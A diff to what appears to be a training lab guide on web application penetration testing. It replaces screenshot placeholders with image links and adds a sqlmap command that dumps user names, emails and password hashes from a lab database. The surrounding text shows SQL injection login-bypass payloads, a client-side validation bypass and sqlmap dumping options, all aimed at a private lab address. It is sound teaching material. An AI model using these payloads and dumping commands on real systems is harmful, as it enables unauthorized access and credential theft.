@@ -25,7 +25,7 @@ Burp Suite is the workhorse: the browser proxies every request through Burp (`12
 # Proxy → Intercept: load http://192.168.77.80/ to confirm the request appears in Burp
 ```
 
-![image](PASTE-SCREENSHOT-burp-intercepting-lab-url.png)
+<img width="594" height="353" alt="image" src="https://github.com/user-attachments/assets/23a7f84c-865e-4ecc-bee7-a3f21724a27f" />
 
 **Prerequisites completed**
 
@@ -79,7 +79,7 @@ Burp Suite is the workhorse: the browser proxies every request through Burp (`12
 
 **Do:** Read the rules of engagement, note the lab URL (`http://192.168.77.80/`) and starter account (`m.holloway@electra.lab` / `password123`), then complete the Burp proxy setup. Confirm a request to the lab URL appears frozen in **Proxy → Intercept**.
 
-![image](PASTE-SCREENSHOT-burp-intercept-lab-url.png)
+<img width="617" height="392" alt="image" src="https://github.com/user-attachments/assets/2536c171-1aca-4037-9e4a-0b2efb6b9799" />
 
 **What this reveals to an attacker:** Nothing is attacked yet - this establishes the tap. Once the browser proxies through Burp, every request and response is visible and editable before it leaves the machine, which is the precondition for every tampering step that follows. The key realisation is that the browser is only a convenient UI; the real attack surface is the HTTP request, and Burp is where that request is controlled.
 
@@ -198,8 +198,7 @@ The server executes `SELECT * FROM users WHERE email = '' OR '1'='1' #' AND pass
 | `' OR '1'='1' LIMIT 3,1-- -`          | pick a different row                          |
 | password field: `') OR ('1'='1`      | injection through the password field (wrapped in `MD5('...')`) |
 
-![image](PASTE-SCREENSHOT-customer-dashboard-marcus-holloway.png)
-![image](PASTE-SCREENSHOT-staff-billing-console.png)
+https://drive.google.com/file/d/1dTBcOjNVfnXPfvKQsGLeBH8JsYk01MRY/view?usp=sharing
 
 > **Client-side validation note:** if a form refuses the payload (`type="email"` asking for an `@`), that check runs only in the browser. Defeat it by right-click → Inspect → change `type="email"` to `type="text"`, or edit the request in Burp Repeater - nothing the browser checks can reach the request once it leaves the browser. On the current lab the email field is a plain text box, so the payload submits with no complaint.
 
@@ -360,8 +359,14 @@ sqlmap -u "http://192.168.77.80/login" --data="email=test@test.com&password=test
 ```
 sqlmap recognises MD5 and cracks what it can with its built-in dictionary (`password (password123)`); save the leftovers for Task 11. Add `--cookie="laravel_session=..."` for authenticated pages, `--flush-session` when results are cached, `--no-cast`/`--hex` for retrieval issues.
 
-![image](PASTE-SCREENSHOT-sqlmap-injection-point-block.png)
-![image](PASTE-SCREENSHOT-sqlmap-completed-dump.png)
+<img width="611" height="306" alt="image" src="https://github.com/user-attachments/assets/25414b72-76a5-449c-92b1-fc456b82f2ae" />
+
+```
+sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users -C name,email,password --dump
+```
+
+<img width="565" height="250" alt="image" src="https://github.com/user-attachments/assets/8cdb8974-ebaa-406d-9451-2d9d0628546d" />
+
 
 **What this reveals to an attacker:** sqlmap turns the manual proofs from Tasks 8-9 into hundreds of reliable automated requests - detecting the technique, enumerating databases/tables/columns, and dumping (and opportunistically cracking) credentials in minutes. It is the industry-standard tool, and reading its injection-point block (parameter, type, title) is what separates understanding from "it just ran". The same commands transfer unchanged to the graded follow-up application.
 
